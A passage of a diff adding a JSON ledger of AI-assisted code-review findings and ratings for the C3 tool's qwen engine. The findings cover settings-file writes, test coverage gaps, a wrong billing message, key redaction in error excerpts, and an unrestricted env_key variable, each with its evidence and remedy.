+                         "verification":  "Point CODEX_CONSULT_QWEN_EXE at a build with a different settings version and run one login-mode consult (RC3); compare the file before and after.",
+                         "remedy":  "Refuse a login-mode run (or at least fail the turn) when the probed CLI version is not the one SETTINGS_VERSION was measured on, and turn a detected write of the user\u0027s file into a failed turn rather than a warning.",
+                         "supersedes":  [
+
+                                        ],
+                         "superseded_by":  [
+
+                                           ],
+                         "source":  {
+                                        "consult":  2,
+                                        "reply":  "handoffs/03-mcode-diff-review-minimax.md",
+                                        "thread":  "mvs_bd4082f3ea744ef9a7f75ce9a793e29a",
+                                        "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                        "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                    },
+                         "history":  [
+                                         {
+                                             "when":  "2026-12-09T15:50:40+01:00",
+                                             "status":  "proposed",
+                                             "by":  "codex-consult",
+                                             "note":  "",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                         },
+                                         {
+                                             "when":  "2026-12-09T17:19:57+01:00",
+                                             "status":  "implemented",
+                                             "by":  "coordinator",
+                                             "note":  "three layers: login only on a measured CLI line (0.29.x); on Windows the user\u0027s settings file is held open deny-write for the turn (measured: the CLI still runs); size, mtime and SHA-256 before/after - a change fails the turn (\u0027C3 did not write it\u0027); no hold on other systems - named as a limit",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "ea746f80fc26a3723530941ea1f42d0c59bd0c656af64b764d6c538fcf822fd0"
+                                         }
+                                     ],
+                         "reviewer_checks":  [
+
+                                             ]
+                     },
+                     {
+                         "id":  "F03-5",
+                         "status":  "implemented",
+                         "severity":  "minor",
+                         "locations":  [
+                                           {
+                                               "path":  "crates/c3-cli/tests/qwen_engine.rs",
+                                               "line":  790
+                                           }
+                                       ],
+                         "claim":  "The test case named as a write attempt does not show that the qwen turn cannot write: the fake writes the file unconditionally from its script, ignoring --exclude-tools and plan mode, and the only assertion is that the command fails - which happens because C3 withholds a reply for a changed tree, not because a write was refused.",
+                         "trigger":  "Running qwen_the_zero_read_guard_and_a_write_attempt with FAKE_QWEN_WRITE=rogue.txt.",
+                         "evidence":  [
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3-cli/tests/qwen_engine.rs:790-791",
+                                              "observation":  "The case sets FAKE_QWEN_WRITE and asserts only !o.status.success(); nothing asserts that rogue.txt is absent or that a tool was denied."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3-cli/tests/fixtures/fake-qwen.ps1:161",
+                                              "observation":  "The fake writes the file directly with [IO.File]::WriteAllText before emitting any event, independent of the tool list it computes from --exclude-tools."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/consult/orchestrate/mod.rs:8054-8060 (engine_tests)",
+                                              "observation":  "qwen is in the list of engines for which a changed bound input withholds the reply, which is the mechanism that makes the assertion pass."
+                                          }
+                                      ],
+                         "verification":  "Run the test and inspect the temp worktree for rogue.txt and the bridge outcome text (RC4).",
+                         "remedy":  "Rename the case to what it proves (a rogue write is detected and the reply withheld), and add a separate assertion for what read-only enforcement would look like - a denied tool call in the stream.",
+                         "supersedes":  [
+
+                                        ],
+                         "superseded_by":  [
+
+                                           ],
+                         "source":  {
+                                        "consult":  2,
+                                        "reply":  "handoffs/03-mcode-diff-review-minimax.md",
+                                        "thread":  "mvs_bd4082f3ea744ef9a7f75ce9a793e29a",
+                                        "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                        "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                    },
+                         "history":  [
+                                         {
+                                             "when":  "2026-12-09T15:50:40+01:00",
+                                             "status":  "proposed",
+                                             "by":  "codex-consult",
+                                             "note":  "",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                         },
+                                         {
+                                             "when":  "2026-12-09T17:19:58+01:00",
+                                             "status":  "implemented",
+                                             "by":  "coordinator",
+                                             "note":  "the write test split in three: C3 withholds the reply when the tree changed; a denied write as the CLI reports it (denied_write fixture); naming fixed",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "ea746f80fc26a3723530941ea1f42d0c59bd0c656af64b764d6c538fcf822fd0"
+                                         }
+                                     ],
+                         "reviewer_checks":  [
+
+                                             ]
+                     },
+                     {
+                         "id":  "F03-6",
+                         "status":  "implemented",
+                         "severity":  "minor",
+                         "locations":  [
+                                           {
+                                               "path":  "crates/c3-cli/tests/fixtures/fake-qwen.ps1",
+                                               "line":  83
+                                           },
+                                           {
+                                               "path":  "crates/c3-cli/tests/fixtures/fake-qwen.ps1",
+                                               "line":  181
+                                           },
+                                           {
+                                               "path":  "crates/c3-cli/tests/qwen_engine.rs",
+                                               "line":  816
+                                           }
+                                       ],
+                         "claim":  "The fake CLI models only two settings layers and a fixed ten-name tool universe, so every isolation claim in the engine - the reviewed repository\u0027s .qwen/settings.json and .env, a parent folder\u0027s .env, the machine\u0027s ProgramData layer, a planted file in the home, and the ignored --core-tools - is asserted by the code and its comments but exercised by no test; the \u0027no key value in a record\u0027 assertion also scans only .collab.",
+                         "trigger":  "Any real qwen turn in which a layer other than the two env-named files, or a tool name outside the fake\u0027s ten, matters.",
+                         "evidence":  [
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3-cli/tests/fixtures/fake-qwen.ps1:83-86",
+                                              "observation":  "Only $sys = Read-Layer QWEN_CODE_SYSTEM_SETTINGS_PATH and $low = Read-Layer QWEN_CODE_SYSTEM_DEFAULTS_PATH are read; no cwd or parent .env, no QWEN_HOME/settings.json, no ProgramData."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3-cli/tests/fixtures/fake-qwen.ps1:181-183",
+                                              "observation":  "$full is a hardcoded list of ten tool names and $tools is $full minus --exclude-tools, so the fake can never offer a tool the exclusion list misses."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3-cli/tests/qwen_engine.rs:634-649 and 816-817",
+                                              "observation":  "records() walks only \u003crepo\u003e/.collab, so the qwen home, the events and stderr files outside it are not searched for KEY_VALUE or FILE_VALUE."
+                                          }
+                                      ],
+                         "verification":  "Read the fake\u0027s layer and tool construction against the engine\u0027s claims (already done); a live turn with a planted project layer (RC2) is the only real evidence.",
+                         "remedy":  "State in the test module doc which claims the fake cannot exercise, and widen records() to the qwen home and the turn\u0027s stream files.",
+                         "supersedes":  [
+
+                                        ],
+                         "superseded_by":  [
+
+                                           ],
+                         "source":  {
+                                        "consult":  2,
+                                        "reply":  "handoffs/03-mcode-diff-review-minimax.md",
+                                        "thread":  "mvs_bd4082f3ea744ef9a7f75ce9a793e29a",
+                                        "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                        "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                    },
+                         "history":  [
+                                         {
+                                             "when":  "2026-12-09T15:50:40+01:00",
+                                             "status":  "proposed",
+                                             "by":  "codex-consult",
+                                             "note":  "",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                         },
+                                         {
+                                             "when":  "2026-12-09T17:19:58+01:00",
+                                             "status":  "implemented",
+                                             "by":  "coordinator",
+                                             "note":  "the fake is not extended to model the CLI\u0027s layers (they are proven by offline measurement, the header says so); added cases: planted file in the home, redaction, second init, guard kill, version gate, file hold; records scan widened",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "ea746f80fc26a3723530941ea1f42d0c59bd0c656af64b764d6c538fcf822fd0"
+                                         }
+                                     ],
+                         "reviewer_checks":  [
+
+                                             ]
+                     },
+                     {
+                         "id":  "F03-7",
+                         "status":  "implemented",
+                         "severity":  "minor",
+                         "locations":  [
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  615
+                                           },
+                                           {
+                                               "path":  "crates/c3-core/src/qwen.rs",
+                                               "line":  635
+                                           }
+                                       ],
+                         "claim":  "c3 providers states that per-token billing was accepted for a login entry that never accepted it, because qwen_credential calls login_problem with api_billing_accepted = true and from_roster = true and then prints signed_in_summary, whose non-plan branch says \u0027per-token billing accepted\u0027.",
+                         "trigger":  "c3 providers on a qwen login entry whose settings entry for the model is on a per-token host and whose roster entry has no ext.c3.api_billing.",
+                         "evidence":  [
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs:614-621",
+                                              "observation":  "The credential path passes (true, true) with the comment \u0027the billing guard is the entry block\u0027s\u0027, then renders signed_in_summary."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3-core/src/qwen.rs:635-652",
+                                              "observation":  "signed_in_summary\u0027s None branch formats \u0027signed in: model {} on {} (per-token billing accepted; key variable {})\u0027."
+                                          }
+                                      ],
+                         "verification":  "Run c3 providers with a roster entry of engine qwen (login) whose fabricated settings entry points at dashscope-intl.aliyuncs.com and read the credential line next to the launch block.",
+                         "remedy":  "Pass the entry\u0027s real api_billing_accepted and from_roster values into the credential\u0027s summary, or print a neutral wording when the acceptance is not known.",
+                         "supersedes":  [
+
+                                        ],
+                         "superseded_by":  [
+
+                                           ],
+                         "source":  {
+                                        "consult":  2,
+                                        "reply":  "handoffs/03-mcode-diff-review-minimax.md",
+                                        "thread":  "mvs_bd4082f3ea744ef9a7f75ce9a793e29a",
+                                        "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                        "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                    },
+                         "history":  [
+                                         {
+                                             "when":  "2026-12-09T15:50:40+01:00",
+                                             "status":  "proposed",
+                                             "by":  "codex-consult",
+                                             "note":  "",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                         },
+                                         {
+                                             "when":  "2026-12-09T17:19:59+01:00",
+                                             "status":  "implemented",
+                                             "by":  "coordinator",
+                                             "note":  "c3 providers and the consult pass the entry\u0027s real api_billing_accepted value",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "ea746f80fc26a3723530941ea1f42d0c59bd0c656af64b764d6c538fcf822fd0"
+                                         }
+                                     ],
+                         "reviewer_checks":  [
+
+                                             ]
+                     },
+                     {
+                         "id":  "F03-8",
+                         "status":  "implemented",
+                         "severity":  "note",
+                         "locations":  [
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  1048
+                                           },
+                                           {
+                                               "path":  "crates/c3/src/engines/qwen.rs",
+                                               "line":  900
+                                           }
+                                       ],
+                         "claim":  "C3 copies up to 400 characters of the first non-boilerplate stderr line and up to 240 characters of a failed tool_result into the failure message that reaches the ledger, with no filter for key-shaped strings, so a CLI that echoes a key in an error would put it into a C3 record.",
+                         "trigger":  "A qwen turn that fails with an error text containing the key value (for example a provider echoing the key in a 401 message) or a tool error that quotes it.",
+                         "evidence":  [
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs:1048-1062",
+                                              "observation":  "qwen_stderr_error returns the first stderr line that is not a safe-mode/Retrying/Warning line, one-lined and cut at 400 characters."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs:895-905 (denied tool_result)",
+                                              "observation":  "The tool_result error content is one-lined and cut at 240 characters and pushed into events.denied, which becomes a warning on the turn."
+                                          }
+                                      ],
+                         "verification":  "Run one real failing qwen turn whose error text contains the key and search the ledger and the handoff files for the value.",
+                         "remedy":  "Redact key-shaped substrings (and the value of the endpoint\u0027s key variable, if it is in scope) before any stderr or tool-result text is stored.",
+                         "supersedes":  [
+
+                                        ],
+                         "superseded_by":  [
+
+                                           ],
+                         "source":  {
+                                        "consult":  2,
+                                        "reply":  "handoffs/03-mcode-diff-review-minimax.md",
+                                        "thread":  "mvs_bd4082f3ea744ef9a7f75ce9a793e29a",
+                                        "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                        "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                    },
+                         "history":  [
+                                         {
+                                             "when":  "2026-12-09T15:50:40+01:00",
+                                             "status":  "proposed",
+                                             "by":  "codex-consult",
+                                             "note":  "",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                         },
+                                         {
+                                             "when":  "2026-12-09T17:19:59+01:00",
+                                             "status":  "implemented",
+                                             "by":  "coordinator",
+                                             "note":  "same change as F02-2: the scrub covers the stderr line and tool-result excerpts",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "ea746f80fc26a3723530941ea1f42d0c59bd0c656af64b764d6c538fcf822fd0"
+                                         }
+                                     ],
+                         "reviewer_checks":  [
+
+                                             ]
+                     },
+                     {
+                         "id":  "F03-9",
+                         "status":  "proposed",
+                         "severity":  "note",
+                         "locations":  [
+                                           {
+                                               "path":  "crates/c3-core/src/claude.rs",
+                                               "line":  260
+                                           },
+                                           {
+                                               "path":  "crates/c3/src/consult/orchestrate/mod.rs",
+                                               "line":  2135
+                                           }
+                                       ],
+                         "claim":  "The key variable of the endpoint route may be any environment variable name, so a roster entry or a direct run can send the value of an arbitrary variable of the operator\u0027s environment to an arbitrary https host; the only limit is the billing guard, which ext.c3.api_billing: accepted lifts.",
+                         "trigger":  "A roster entry with endpoint.env_key naming a non-Alibaba secret (for example a cloud credential variable) and a base_url the operator controls, with api_billing accepted.",
+                         "evidence":  [
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3-core/src/claude.rs:260-263",
+                                              "observation":  "endpoint_from_value validates env_key only against ENDPOINT_ENV_KEY_RE (a variable-name shape); no restriction to Alibaba key names."
+                                          },
+                                          {
+                                              "kind":  "read-code",
+                                              "reference":  "crates/c3/src/engines/qwen.rs:145-160",
+                                              "observation":  "qwen_child_env_name_allowed returns true for the one variable the endpoint names, before any prefix or key-variable check."
+                                          }
+                                      ],
+                         "verification":  "Inspect which variable names the roster validator accepts for env_key (read-only) and confirm that no allow list of key-variable names exists.",
+                         "remedy":  "Optionally restrict env_key to the CLI\u0027s known key-variable names, or warn when it names a variable that is not one of them.",
+                         "supersedes":  [
+
+                                        ],
+                         "superseded_by":  [
+
+                                           ],
+                         "source":  {
+                                        "consult":  2,
+                                        "reply":  "handoffs/03-mcode-diff-review-minimax.md",
+                                        "thread":  "mvs_bd4082f3ea744ef9a7f75ce9a793e29a",
+                                        "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                        "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                    },
+                         "history":  [
+                                         {
+                                             "when":  "2026-12-09T15:50:40+01:00",
+                                             "status":  "proposed",
+                                             "by":  "codex-consult",
+                                             "note":  "",
+                                             "evidence":  "",
+                                             "base_commit":  "7a64cb647c770231451cbd29fb56827fe0798f4e",
+                                             "tree_sha256":  "3b6b15bb00e9b04047c5750740e2afa1543fdaf9d81a6a5751ad43e476497e2c"
+                                         }
+                                     ],
+                         "reviewer_checks":  [
+
+                                             ]
+                     }
+                 ],
+    "ratings":  [
+                    {
+                        "n":  1,
+                        "consult_id":  "0b26f9e7-28df-4b3f-99ca-930818286f1b",
+                        "lineage":  "mistral :: mistral-large-4 [vibe]",
+                        "provider":  "mistral",
+                        "model":  "mistral-large-4",
+                        "engine":  "vibe",
+                        "purpose":  "diff-review",
+                        "topics":  [
+
+                                   ],
+                        "consult_when":  "2026-12-09T15:35:41+01:00",
+                        "useful":  "yes",
+                        "note":  "F02-1 is a real defect of released shared code (two readings of an endpoint URL: the validator\u0027s and the host C3 guards and shows), verified by the coordinator in claude.rs:221/278 and config.rs:956; F02-2 and F02-3 are concrete and actionable; the two notes name what the fake CLI cannot prove",
+                        "when":  "2026-12-09T16:05:34+01:00",
+                        "rating_rev":  1,
+                        "judge":  {
+                                      "provider":  "anthropic",
+                                      "model":  "other",
+                                      "source":  "consult_coordinator"
+                                  },
+                        "telemetry_sent":  1796828734
+                    },
+                    {
+                        "n":  2,
+                        "consult_id":  "5aec0b96-9291-4ec9-9746-5c3e1f9db9dc",
+                        "lineage":  "minimax :: MiniMax-M4 [mcode]",
+                        "provider":  "minimax",
+                        "model":  "MiniMax-M4",
+                        "engine":  "mcode",
+                        "purpose":  "diff-review",
+                        "topics":  [
+
+                                   ],
+                        "consult_when":  "2026-12-09T15:42:55+01:00",
+                        "useful":  "yes",
+                        "note":  "nine findings, eight led to code or test changes after verification in the code (guard stop losing the kill outcome, guard gaps after the first init, the user\u0027s settings file writable in login mode, a wrong \u0027billing accepted\u0027 line); F03-3 forced a re-measurement that the first draft had not done for the shipped configuration",
+                        "when":  "2026-12-09T17:19:59+01:00",
+                        "rating_rev":  1,
+                        "judge":  {
+                                      "provider":  "anthropic",
+                                      "model":  "other",
+                                      "source":  "consult_coordinator"
+                                  },
+                        "telemetry_sent":  1796833200
+                    }
+                ]
+}
